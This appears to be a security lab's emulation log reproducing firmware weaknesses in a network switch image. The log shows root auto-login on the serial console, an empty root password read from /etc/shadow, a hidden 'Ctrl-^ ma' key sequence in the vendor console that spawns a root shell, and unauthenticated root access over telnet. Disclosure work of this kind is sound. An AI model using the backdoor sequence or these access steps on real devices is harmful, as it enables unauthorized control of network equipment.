@@ -1,0 +1,136 @@
+[   0.0s] === B14-29 SNR-S4350X-24(48)FC_V707R401C008: full-system QEMU, vendor kernel Image + built-in initramfs (sha256 of the delivery ZIP e32eb42fd5afe918e08ad1aea90af4a413b4c4c850223a1312ea8872ed29a209) ===
+[   0.0s] host: manakaao, QEMU emulator version 10.2.1 (Debian 1:10.2.1+ds-1ubuntu3.3)
+[   0.0s] $ qemu-system-aarch64 -name B14-29-console -machine virt,gic-version=3 -cpu cortex-a53 -accel tcg -smp 4 -m 2048 -nodefaults -display none -monitor none -nic none -no-reboot -kernel _work/Image -append 'console=ttyAMA0,115200 earlycon=pl011,mmio32,0x09000000 loglevel=7 panic=-1 systemd.show_status=1 systemd.log_target=console systemd.log_color=0' -initrd _work/emu/overlay.cpio -chardev socket,id=con0,path=_work/emu/c.sock,server=on,wait=off -serial chardev:con0 -chardev socket,id=ctl0,path=_work/emu/ctl.sock,server=on,wait=off -serial chardev:ctl0
+[   0.1s] serial console ttyAMA0 (console_raw.log) and lab control port ttyAMA1 (ctl_raw.log) attached through private UNIX sockets
+[  20.1s] vendor /etc/init.sh running (only lab change: tmpfs instead of NOR/eMMC mounts)
+[T+   0.8s] vendor unit printed "Started Serial Getty on ttyAMA0"; no "login:" / "Password:" prompt follows (serial-getty@.service: agetty -n -a root)
+[T+  60.2s] lab control channel (ttyAMA1, /bin/sh -i from b14-ctl.service) is up: multi-user.target reached (after 7 attempt(s))
+[T+  73.0s] [control ttyAMA1] $ i=0; while ! pidof nos_console >/dev/null && [ $i -lt 90 ]; do sleep 2; i=$((i+1)); done; echo "nos_console pid=$(pidof nos_console) started $((i*2)) s after the control channel"
+        (i+1)); done; echo "nos_console pid=$(pidof nos_console) started $((i*2)) s afte
+        
+        r the control channel"; echo __B14_END__1$?
+        nos_console pid=546 started 12 s after the control channel
+        (exit status 0)
+
+[T+  73.0s] --- lab control channel (ttyAMA1): the vendor processes on the console ---
+[T+  73.8s] [control ttyAMA1] $ /usr/bin/python3 /b14_proc.py
+        pid=183   ppid=1     uid=0   stdin=/dev/ttyAMA0 cmd=-sh
+        pid=513   ppid=1     uid=0   stdin=/dev/ttyAMA1 cmd=/bin/sh -i
+        pid=546   ppid=183   uid=0   stdin=/dev/ttyAMA0 cmd=/nos_console
+        (exit status 0)
+
+[T+  75.0s] [control ttyAMA1] $ kill -9 $(pidof nos_console); sleep 1
+        (exit status 0)
+
+[T+  76.2s] the serial-getty@ttyAMA0 auto-login shell answered on ttyAMA0 (no credentials were ever requested) (after 1 attempt(s))
+[T+  76.2s] --- inside the serial-getty@ttyAMA0 auto-login shell (agetty -n -a root -> login -f root -> -sh) ---
+[T+  76.4s] [console ttyAMA0] $ id
+        uid=0(root) gid=0(root) groups=0(root),10(wheel)
+        (exit status 0)
+
+[T+  76.6s] [console ttyAMA0] $ echo "this shell: pid=$$ parent_pid=$PPID parent=$(cat /proc/$PPID/comm)"
+        o __B14_END__2$?
+        this shell: pid=183 parent_pid=1 parent=systemd
+        (exit status 0)
+
+[T+  76.8s] [console ttyAMA0] $ tty; uname -srm; cat /proc/device-tree/model; echo
+        /dev/ttyAMA0
+        Linux 5.4.210 aarch64
+        linux,dummy-virt
+        (exit status 0)
+
+[T+  77.0s] [console ttyAMA0] $ head -n1 /etc/shadow
+        root::10933:0:99999:7:::
+        (exit status 0)
+
+[T+  77.2s] [console ttyAMA0] $ ls -l /sbin/init
+        lrwxrwxrwx    1 1027     1027            22 Aug 20  2024 /sbin/init -> ../lib/systemd/systemd
+        (exit status 0)
+
+[T+  77.4s] [console ttyAMA0] $ grep -n '^ExecStart' /usr/lib/systemd/system/serial-getty@.service
+        _END__6$?
+        34:ExecStart=-/sbin/agetty -o '-p -f root' -n -a root --keep-baud "9600",115200,57600,38400,9600 %I $TERM
+        (exit status 0)
+
+[T+  77.7s] [console ttyAMA0] $ python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",8686));s.listen(1);c,a=s.accept();time.sleep(900)' &
+        T,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",8686));s.listen(1);c,a=s.accept();t
+        
+        ime.sleep(900)' & echo __B14_END__7$?
+        (exit status 0)
+
+[T+  78.9s] [console ttyAMA0] $ sleep 1; netstat -lnt 2>/dev/null | grep ':8686'
+        tcp        0      0 127.0.0.1:8686          0.0.0.0:*               LISTEN      
+        (exit status 0)
+
+[T+  79.1s] [console ttyAMA0] $ echo $$ > /tmp/nos_pid; cat /tmp/nos_pid
+        183
+        (exit status 0)
+
+[T+  82.1s] --- typed: /nos_console   (the vendor console client again, in the foreground of ttyAMA0; lab: its NOS-side peer 127.0.0.1:8686 is a stand-in TCP listener and /tmp/nos_pid names a live process) ---
+[T+  83.3s] a shell answered on ttyAMA0 after the 3-byte sequence 0x1e 'm' 'a' (Ctrl-^ ma) -> /nos_console main() runs system("/bin/sh"), 0x4022c4 (after 1 attempt(s))
+[T+  83.3s] --- inside the shell spawned by /nos_console ---
+[T+  83.5s] [console ttyAMA0] $ id
+        uid=0(root) gid=0(root) groups=0(root),10(wheel)
+        (exit status 0)
+
+[T+  83.7s] [console ttyAMA0] $ echo "this shell: pid=$$ parent_pid=$PPID parent=$(cat /proc/$PPID/comm)"
+        o __B14_END__11$?
+        this shell: pid=566 parent_pid=565 parent=nos_console
+        (exit status 0)
+
+[T+  83.9s] [console ttyAMA0] $ ps | grep -e console -e ' sh'
+          565 root      0:00 /nos_console
+        (exit status 0)
+
+[T+  87.1s] [control ttyAMA1] $ kill -9 $(pidof nos_console); sleep 1
+        (exit status 0)
+
+[T+  89.1s] --- typed: exit   (back to /nos_console, which is then stopped from the control channel: console is the auto-login shell again) ---
+[T+  89.3s] [console ttyAMA0] $ id
+        uid=0(root) gid=0(root) groups=0(root),10(wheel)
+        (exit status 0)
+
+[T+  89.5s] [console ttyAMA0] $ netstat -lntup 2>/dev/null
+        Active Internet connections (only servers)
+        Proto Recv-Q Send-Q Local Address           Foreign Address         State       PID/Program name    
+        tcp        0      0 0.0.0.0:5355            0.0.0.0:*               LISTEN      173/systemd-resolve
+        tcp        0      0 127.0.0.1:8686          0.0.0.0:*               LISTEN      560/python3
+        tcp        0      0 127.0.0.53:53           0.0.0.0:*               LISTEN      173/systemd-resolve
+        tcp        0      0 :::5355                 :::*                    LISTEN      173/systemd-resolve
+        udp        0      0 127.0.0.53:53           0.0.0.0:*                           173/systemd-resolve
+        udp        0      0 0.0.0.0:5355            0.0.0.0:*                           173/systemd-resolve
+        udp        0      0 :::5355                 :::*                                173/systemd-resolve
+        (exit status 0)
+
+[T+  89.7s] [console ttyAMA0] $ echo "listeners on tcp/23: $(netstat -lnt 2>/dev/null | grep -c ':23 ')"
+         __B14_END__15$?
+        listeners on tcp/23: 0
+        (exit status 0)
+
+[T+  89.9s] [console ttyAMA0] $ /etc/init.d/S50telnet start
+        Starting telnetd: OK
+        (exit status 0)
+
+[T+  91.1s] [console ttyAMA0] $ sleep 1; netstat -lntp 2>/dev/null | grep ':23 '
+        tcp        0      0 :::23                   :::*                    LISTEN      580/telnetd
+        (exit status 0)
+
+[T+ 102.3s] [console ttyAMA0] $ /usr/bin/python3 /b14_telnet_client.py 127.0.0.1 23 'id; tty; head -n1 /etc/shadow'
+        adow'; echo __B14_END__18$?
+        client: no login / no password sent; first bytes from server = b'\xff\xfd\x01\xff\xfd\x1f\xff\xfb\x01\xff\xfb\x03\r\r\n# '
+        client: sent 'id; tty; head -n1 /etc/shadow' -> 121 bytes:
+        id; tty; head -n1 /etc/shadow
+        uid=0(root) gid=0(root) groups=0(root),10(wheel)
+        /dev/pts/0
+        root::10933:0:99999:7:::
+        # 
+        (exit status 0)
+
+[T+ 102.5s] [console ttyAMA0] $ ps | grep -e telnetd -e 'ash'
+          580 root      0:00 /usr/sbin/telnetd -l /bin/ash
+          590 root      0:00 grep -e telnetd -e ash
+        (exit status 0)
+
+[T+ 102.5s] end of session
+[ 123.6s] terminating the VM (SIGTERM to qemu pid 271760)
+[ 123.7s] qemu exit code 0; raw serial logs: console_raw.log (48091 bytes), ctl_raw.log
